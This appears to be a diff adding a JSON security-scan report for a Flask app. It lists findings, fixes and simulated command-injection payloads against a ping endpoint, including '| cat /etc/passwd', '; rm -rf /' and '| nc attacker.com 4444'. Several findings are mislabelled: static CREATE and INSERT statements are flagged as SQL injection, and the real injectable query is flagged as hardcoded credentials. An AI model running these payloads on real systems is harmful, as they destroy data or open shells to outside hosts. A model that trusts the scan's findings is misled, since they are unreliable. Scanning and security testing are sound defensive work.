@@ -1,0 +1,140 @@
+{
+  "scan_id": "2724c83c",
+  "timestamp": "2026-05-21T00:32:59.071152",
+  "scanner": "SentinelFlow Complete v4.0",
+  "powered_by": "Grae-X Labs",
+  "security_score": 0,
+  "risk_metrics": {
+    "risk_score": 100,
+    "risk_level": "CRITICAL",
+    "urgency": "IMMEDIATE",
+    "critical_count": 4,
+    "high_count": 2,
+    "medium_count": 1,
+    "estimated_fix_hours": 21,
+    "cve_equivalent": 10
+  },
+  "vulnerabilities": [
+    {
+      "id": "CRI-1",
+      "name": "SQL Injection",
+      "severity": "CRITICAL",
+      "cvss": 9.8,
+      "location": "app.py:13",
+      "description": "String concatenation in SQL query",
+      "code_snippet": "conn.execute(\"CREATE TABLE IF NOT EXISTS users (id INTEGER, username TEXT, password TEXT)\")",
+      "fix": "Use parameterized queries: cursor.execute('SELECT * FROM users WHERE username=?', (username,))"
+    },
+    {
+      "id": "CRI-2",
+      "name": "SQL Injection",
+      "severity": "CRITICAL",
+      "cvss": 9.8,
+      "location": "app.py:14",
+      "description": "String concatenation in SQL query",
+      "code_snippet": "conn.execute(\"INSERT OR IGNORE INTO users VALUES (1, 'admin', 'admin123')\")",
+      "fix": "Use parameterized queries: cursor.execute('SELECT * FROM users WHERE username=?', (username,))"
+    },
+    {
+      "id": "CRI-3",
+      "name": "SQL Injection",
+      "severity": "CRITICAL",
+      "cvss": 9.8,
+      "location": "app.py:15",
+      "description": "String concatenation in SQL query",
+      "code_snippet": "conn.execute(\"INSERT OR IGNORE INTO users VALUES (2, 'user', 'password123')\")",
+      "fix": "Use parameterized queries: cursor.execute('SELECT * FROM users WHERE username=?', (username,))"
+    },
+    {
+      "id": "HIG-4",
+      "name": "Hardcoded Credentials",
+      "severity": "HIGH",
+      "cvss": 7.5,
+      "location": "app.py:24",
+      "description": "Plaintext credentials in code",
+      "code_snippet": "password = request.json.get('password')",
+      "fix": "Use environment variables: password = os.getenv('DB_PASSWORD')"
+    },
+    {
+      "id": "HIG-5",
+      "name": "Hardcoded Credentials",
+      "severity": "HIGH",
+      "cvss": 7.5,
+      "location": "app.py:28",
+      "description": "Plaintext credentials in code",
+      "code_snippet": "query = f\"SELECT * FROM users WHERE username='{username}' AND password='{password}'\"",
+      "fix": "Use environment variables: password = os.getenv('DB_PASSWORD')"
+    },
+    {
+      "id": "CRI-6",
+      "name": "Command Injection",
+      "severity": "CRITICAL",
+      "cvss": 9.0,
+      "location": "app.py:39",
+      "description": "User input passed to shell",
+      "code_snippet": "result = subprocess.check_output(f\"ping -c 1 {host}\", shell=True)",
+      "fix": "Use subprocess.run(['ping', '-c', '1', host])"
+    },
+    {
+      "id": "MED-7",
+      "name": "Debug Mode Enabled",
+      "severity": "MEDIUM",
+      "cvss": 5.0,
+      "location": "app.py:60",
+      "description": "Debug mode exposes sensitive info",
+      "code_snippet": "app.run(debug=True, host='0.0.0.0', port=5000)",
+      "fix": "Set debug=False in production"
+    }
+  ],
+  "ai_insights": "\u2554\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2557\n\u2551               GRAE-X LABS AI SECURITY INSIGHTS               \u2551\n\u255a\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u255d\n\n\ud83d\udea8 ALERT: 4 CRITICAL, 2 HIGH severity issues\n\n\ud83d\udcca RISK ASSESSMENT:\n   \u2022 Immediate action required for CRITICAL issues\n   \u2022 Potential attack vectors identified: SQL Injection, Command Injection\n   \u2022 Estimated compromise time: < 1 hour if exploited\n\n\ud83c\udfaf PRIORITIZED REMEDIATION:\n   1. SQL Injection - app.py:13\n      \u2192 Use parameterized queries: cursor.execute('SELECT * FROM users WHERE username=?', (username,))\n   2. SQL Injection - app.py:14\n      \u2192 Use parameterized queries: cursor.execute('SELECT * FROM users WHERE username=?', (username,))\n   3. SQL Injection - app.py:15\n      \u2192 Use parameterized queries: cursor.execute('SELECT * FROM users WHERE username=?', (username,))\n   4. Command Injection - app.py:39\n      \u2192 Use subprocess.run(['ping', '-c', '1', host])\n   5. Hardcoded Credentials - app.py:24\n      \u2192 Use environment variables: password = os.getenv('DB_PASSWORD')\n   6. Hardcoded Credentials - app.py:28\n      \u2192 Use environment variables: password = os.getenv('DB_PASSWORD')\n\n\ud83d\udee1\ufe0f PROACTIVE RECOMMENDATIONS:\n   \u2022 Implement WAF (Web Application Firewall)\n   \u2022 Enable comprehensive logging and monitoring\n   \u2022 Conduct regular security training\n   \u2022 Implement automated security testing in CI/CD",
+  "attack_simulation": [
+    {
+      "timestamp": "2026-05-21T00:32:59.067879",
+      "attack_type": "Command Injection",
+      "payload": "; ls -la",
+      "target": "/ping endpoint",
+      "status": "BLOCKED",
+      "severity": "CRITICAL"
+    },
+    {
+      "timestamp": "2026-05-21T00:32:59.068014",
+      "attack_type": "Command Injection",
+      "payload": "| cat /etc/passwd",
+      "target": "/ping endpoint",
+      "status": "BLOCKED",
+      "severity": "CRITICAL"
+    },
+    {
+      "timestamp": "2026-05-21T00:32:59.068322",
+      "attack_type": "Command Injection",
+      "payload": "&& whoami",
+      "target": "/ping endpoint",
+      "status": "BLOCKED",
+      "severity": "CRITICAL"
+    },
+    {
+      "timestamp": "2026-05-21T00:32:59.068461",
+      "attack_type": "Command Injection",
+      "payload": "; rm -rf /",
+      "target": "/ping endpoint",
+      "status": "BLOCKED",
+      "severity": "CRITICAL"
+    },
+    {
+      "timestamp": "2026-05-21T00:32:59.068596",
+      "attack_type": "Command Injection",
+      "payload": "| nc attacker.com 4444",
+      "target": "/ping endpoint",
+      "status": "BLOCKED",
+      "severity": "CRITICAL"
+    }
+  ],
+  "remediation_summary": {
+    "immediate_actions": [
+      "Use parameterized queries: cursor.execute('SELECT * FROM users WHERE username=?', (username,))",
+      "Use parameterized queries: cursor.execute('SELECT * FROM users WHERE username=?', (username,))",
+      "Use parameterized queries: cursor.execute('SELECT * FROM users WHERE username=?', (username,))",
+      "Use subprocess.run(['ping', '-c', '1', host])"
+    ]
+  }
+}
